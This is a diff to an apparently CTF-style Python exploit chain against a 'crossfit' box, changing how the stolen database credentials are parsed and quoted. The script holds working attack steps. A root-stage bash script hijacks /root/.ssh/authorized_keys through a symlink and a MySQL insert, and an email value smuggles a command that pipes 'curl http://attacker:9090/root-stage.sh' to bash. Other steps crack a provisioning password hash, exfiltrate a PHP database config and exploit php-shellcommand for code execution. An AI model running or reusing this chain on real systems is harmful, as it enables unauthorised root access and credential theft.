@@ -8,6 +8,7 @@ import json
 import os
 import re
 import ssl
+import shlex
 import subprocess
 import threading
 import time
@@ -32,6 +33,7 @@ events = {
     "stage": threading.Event(),
 }
 stage_meta = {}
+db_credentials = {}
 
 
 class Callback(http.server.BaseHTTPRequestHandler):
@@ -71,6 +73,8 @@ class Callback(http.server.BaseHTTPRequestHandler):
 
 def make_root_stage_script():
     public_key = Path("/tmp/ttp-crossfit-key.pub").read_text(encoding="utf-8").strip()
+    db_user = shlex.quote(db_credentials["user"])
+    db_password = shlex.quote(db_credentials["password"])
     return f"""#!/bin/bash
 set -eu
 while [ "$(date +%S)" -lt 5 ]; do sleep 0.2; done
@@ -78,7 +82,7 @@ read -r next_ts rand_num < <(python3 -c 'import ctypes,time; n=int(time.time());
 id=223
 digest=$(printf '%s' "$rand_num$id" | md5sum | cut -d' ' -f1)
 ln -sfn /root/.ssh/authorized_keys "/var/local/$digest"
-mysql --protocol=socket -u crossfit -p'ClubDb-2026!' crossfit -e "INSERT INTO messages (id,name,email,message) VALUES ($id,'ssh-ed25519','nobody@nothing','{public_key}')"
+MYSQL_PWD={db_password} mysql --protocol=socket -u {db_user} crossfit -e "INSERT INTO messages (id,name,email,message) VALUES ($id,'ssh-ed25519','nobody@nothing','{public_key}')"
 curl -fsS "http://attacker:{CALLBACK_PORT}/stage-ready?next=$next_ts&hash=$digest" >/dev/null
 """
 
@@ -290,9 +294,10 @@ def main():
     hash_match = re.search(r"password:\s*'(\$6\$[^']+)'", ansible_text)
     assert hash_match, "Provisioning file did not disclose the expected password hash"
     dbconfig = received["dbconfig"].decode("utf-8", "replace")
-    db_match = re.search(r"new mysqli\('localhost', 'crossfit', '([^']+)'", dbconfig)
+    db_match = re.search(r"new mysqli\('localhost', '([^']+)', '([^']+)'", dbconfig)
     assert db_match, "Database connection details were not present in the PHP config"
-    db_password = db_match.group(1)
+    db_user, db_password = db_match.groups()
+    db_credentials.update({"user": db_user, "password": db_password})
 
     print("[5/8] Crack the real SHA-512-crypt provisioning hash and retrieve the User Flag over SSH", flush=True)
     hank_password = crack_hank_password(hash_match.group(1))
@@ -318,7 +323,7 @@ def main():
     email = '--wrong || bash -c "curl -fsS http://attacker:9090/root-stage.sh | bash"'
     sql = "INSERT INTO users (email) VALUES ('" + email.replace("\\", "\\\\").replace("'", "\\'") + "');"
     encoded = base64.b64encode(sql.encode()).decode()
-    remote = "printf '%s' '" + encoded + "' | base64 -d | MYSQL_PWD='" + db_password + "' mysql -u crossfit crossfit"
+    remote = "printf '%s' '" + encoded + "' | base64 -d | MYSQL_PWD=" + shlex.quote(db_password) + " mysql -u " + shlex.quote(db_user) + " crossfit"
     ssh_run("hank", hank_password, remote)
 
     print("[7/8] Verify the real php-shellcommand 1.6.0 command execution as isaac and stage the privileged archive write", flush=True)
